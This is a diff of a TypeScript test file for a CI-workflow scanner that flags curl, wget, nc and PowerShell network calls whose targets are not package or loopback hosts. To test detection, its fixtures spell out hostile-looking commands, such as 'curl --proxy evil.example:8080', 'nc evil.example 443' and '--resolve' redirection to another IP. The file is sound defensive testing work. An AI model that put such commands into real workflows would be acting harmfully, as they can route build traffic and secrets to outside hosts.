@@ -774,6 +774,72 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
     ]),
     expect: null,
   },
+  {
+    name: "network target tokenizer $( run",
+    diff: diffOf(WF, [
+      `      - run: curl https://registry.npmjs.org/x ${"$(".repeat(N)}`,
+    ]),
+    expect: "of `curl` is not an http(s) URL",
+  },
+  {
+    name: "network target tokenizer ${{ run",
+    diff: diffOf(WF, [
+      `      - run: curl https://registry.npmjs.org/x ${"${{".repeat(N)}`,
+    ]),
+    expect: "of `curl` is not an http(s) URL",
+  },
+  {
+    // The word is never empty: its open quote runs to the final `y`.
+    name: "network target tokenizer quote run",
+    diff: diffOf(WF, [
+      `      - run: curl https://registry.npmjs.org/x ${"'\"".repeat(N)}y`,
+    ]),
+    expect: "of `curl` is not an http(s) URL",
+  },
+  {
+    name: "network target option dash run",
+    diff: diffOf(WF, [
+      `      - run: curl https://registry.npmjs.org/x ${"-".repeat(N)}`,
+    ]),
+    expect: null,
+  },
+  {
+    name: "network target short cluster run",
+    diff: diffOf(WF, [
+      `      - run: curl https://registry.npmjs.org/x -${"o".repeat(N)}`,
+    ]),
+    expect: null,
+  },
+  // Each repeat starts a new command whose `-o` value runs to the end of the row, so
+  // every command's target read covers the rest of the row: the reads share a linear
+  // budget and the row fails closed once it is spent (Issue #5964).
+  ...[
+    ["nested $( commands", "curl -o ", "curl http://localhost -o $("],
+    ["subshell commands", "curl -o ", "curl http://localhost -o ("],
+    ["backtick commands", "curl -o ", "curl http://localhost -o `"],
+  ].map(([name, head, unit]) => ({
+    name: `network target ${name}`,
+    diff: diffOf(WF, [`      - run: ${head}${unit!.repeat(N)}`]),
+    expect: "starts more nested commands on this row than the scan reads",
+  })),
+  {
+    // An unclosed `$(` after `;` already fails the row-wide verdict, so the
+    // per-command target reads are skipped (Issue #5964).
+    name: "network target ;curl $( commands",
+    diff: diffOf(WF, [
+      `      - run: curl http://localhost${
+        "; curl http://localhost -o $( ".repeat(N)
+      }`,
+    ]),
+    expect: "a host could not be read",
+  },
+  {
+    name: "network target redirection digit run",
+    diff: diffOf(WF, [
+      `      - run: curl https://registry.npmjs.org/x ${"1".repeat(N)}x`,
+    ]),
+    expect: "of `curl` is not an http(s) URL",
+  },
 ];
 
 for (const c of HOSTILE) {
@@ -2300,14 +2366,90 @@ Deno.test("a non-http URL on a package or loopback host never clears a network c
       "no literal host could be read",
     );
   }
-  // Unchanged from the base: a URL whose scheme ends in http(s) on a package
-  // host is the call's target.
-  expectSilent(
+  // The command's own target `$TARGET` is unreadable, so an allowed URL beside it no longer clears it (Issue #5964).
+  expectFinding(
     diffOf(WF, ['      - run: curl "$TARGET" https://registry.npmjs.org/x']),
+    WF,
+    2,
+    "of `curl` is not an http(s) URL on a package or loopback host",
   );
-  expectSilent(
+  expectFinding(
     diffOf(WF, ['      - run: curl "$T" git+https://registry.npmjs.org/x']),
+    WF,
+    2,
+    "of `curl` is not an http(s) URL on a package or loopback host",
   );
+});
+
+Deno.test("a network command's own unreadable target fires whatever allowed URLs the row names (Issue #5964)", () => {
+  const rule = "is not an http(s) URL on a package or loopback host";
+  for (
+    const run of [
+      'echo https://registry.npmjs.org/x; curl "$T"',
+      'curl -H "Referer: https://registry.npmjs.org" "$T"',
+      'curl "$(cat url.txt)" https://registry.npmjs.org/x',
+      "curl ${{ env.TARGET }} https://registry.npmjs.org/x",
+      "curl --proxy evil.example:8080 https://registry.npmjs.org/x",
+      "curl --resolve registry.npmjs.org:443:203.0.113.9 https://registry.npmjs.org/x",
+      "curl -K urls.txt https://registry.npmjs.org/x",
+      "wget -i urls.txt https://registry.npmjs.org/x",
+      "pwsh -Command 'Invoke-WebRequest -Uri $T -OutFile x https://registry.npmjs.org/x'",
+      "nc evil.example 443 https://registry.npmjs.org/x",
+    ]
+  ) {
+    expectFinding(diffOf(WF, [`      - run: ${run}`]), WF, 2, rule);
+  }
+  const problemOf = (run: string) =>
+    scanSecretExposure(diffOf(WF, [`      - run: ${run}`]), "main")
+      .findings[0]!.problem;
+  assertStringIncludes(
+    problemOf('curl -H "Referer: https://registry.npmjs.org" "$T"'),
+    "the target `$T` of `curl`",
+  );
+  assertStringIncludes(
+    problemOf("curl --proxy evil.example:8080 https://registry.npmjs.org/x"),
+    "the `--proxy` value `evil.example:8080` of `curl`",
+  );
+});
+
+Deno.test("a re-wrapped network command with an unreadable target fires (Issue #5964)", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: |",
+      '          curl -fsSL "$T" \\',
+      "            https://registry.npmjs.org/x",
+    ]),
+    WF,
+    3,
+    "is not an http(s) URL on a package or loopback host",
+  );
+});
+
+Deno.test("network commands with readable targets stay silent (Issue #5964)", () => {
+  for (
+    const run of [
+      "curl -fsSL -o pkg.tgz --retry 3 https://registry.npmjs.org/x",
+      "curl -fsSLo pkg.tgz https://registry.npmjs.org/x",
+      'curl -H "Accept: application/json" -H "Authorization: Bearer $TOKEN" https://api.github.com/repos/o/r',
+      "wget -qO- https://registry.npmjs.org/x | tar xz",
+      "curl -sSfL https://registry.npmjs.org/x > out.json 2>/dev/null",
+      "curl -fsSL https://registry.npmjs.org/x -o ${{ runner.temp }}/x.tgz",
+      "curl --proxy http://localhost:8080 https://registry.npmjs.org/x",
+      "curl --url https://registry.npmjs.org/x",
+      'curl "https://registry.npmjs.org/x?a=1&b=2"',
+      'curl https://registry.npmjs.org/x # then "$T"',
+      "pwsh -Command 'Invoke-WebRequest -Uri https://registry.npmjs.org/x -OutFile x.tgz -UseBasicParsing'",
+      "iwr -Uri:https://registry.npmjs.org/x -OutFile x.tgz",
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  }
+  expectSilent(diffOf(WF, [
+    "      - run: |",
+    "          curl -fsSL \\",
+    "            -o x.tgz \\",
+    "            https://registry.npmjs.org/x",
+  ]));
 });
 
 Deno.test("a URL written directly after a skipped file:// is still read (PR #5941 review)", () => {
@@ -2702,5 +2844,77 @@ Deno.test("a punycode last label is read as a host: FTP with evil.xn--p1ai fires
     WF,
     2,
     "the quoted call argument `evil.xn--p1ai` reads as a host that is not a package host",
+  );
+});
+
+Deno.test("a `&` inside a redirection does not end a network command (Issue #5964)", () => {
+  expectFinding(
+    diffOf(WF, ['      - run: curl https://registry.npmjs.org/x 2>&1 "$T"']),
+    WF,
+    2,
+    "the target `$T` of `curl`",
+  );
+  expectFinding(
+    diffOf(WF, [
+      '      - run: curl https://registry.npmjs.org/x &>/dev/null "$T"',
+    ]),
+    WF,
+    2,
+    "the target `$T` of `curl`",
+  );
+  expectSilent(
+    diffOf(WF, [
+      "      - run: curl -fsSL https://registry.npmjs.org/x -o x.tgz 2>&1",
+    ]),
+  );
+  expectSilent(
+    diffOf(WF, ["      - run: curl https://registry.npmjs.org/x >&2"]),
+  );
+  expectSilent(
+    diffOf(WF, ["      - run: curl https://registry.npmjs.org/x &> out.log"]),
+  );
+  expectSilent(
+    diffOf(WF, [
+      "      - run: curl https://registry.npmjs.org/x 2>&1 && echo done",
+    ]),
+  );
+});
+
+Deno.test("a wrapped network command whose continuation row is unchanged context stays silent (Issue #5964)", () => {
+  const diff = [
+    `diff --git a/${WF} b/${WF}`,
+    `--- a/${WF}`,
+    `+++ b/${WF}`,
+    "@@ -1,3 +1,3 @@",
+    " jobs:",
+    "-      - run: curl -fsSL https://registry.npmjs.org/pkg/-/pkg-1.0.0.tgz \\",
+    "+      - run: curl -fsSL https://registry.npmjs.org/pkg/-/pkg-1.1.0.tgz \\",
+    "           -o pkg.tgz",
+    "",
+  ].join("\n");
+  expectSilent(diff);
+});
+
+Deno.test("a quoted word shaped like a redirection is an argument, not a redirection (Issue #5964)", () => {
+  for (const op of ['">"', "'<'", "'2>'", '">>"']) {
+    for (const cmd of ["curl", "wget"]) {
+      expectFinding(
+        diffOf(WF, [
+          `      - run: ${cmd} https://registry.npmjs.org/x ${op} "$T"`,
+        ]),
+        WF,
+        2,
+        `of \`${cmd}\` is not an http(s) URL on a package or loopback host`,
+      );
+    }
+  }
+  // An unquoted operator with a quoted path is still a redirection.
+  expectSilent(
+    diffOf(WF, [
+      '      - run: curl https://registry.npmjs.org/x 2>"/dev/null"',
+    ]),
+  );
+  expectSilent(
+    diffOf(WF, ['      - run: curl https://registry.npmjs.org/x > "$OUT"']),
   );
 });
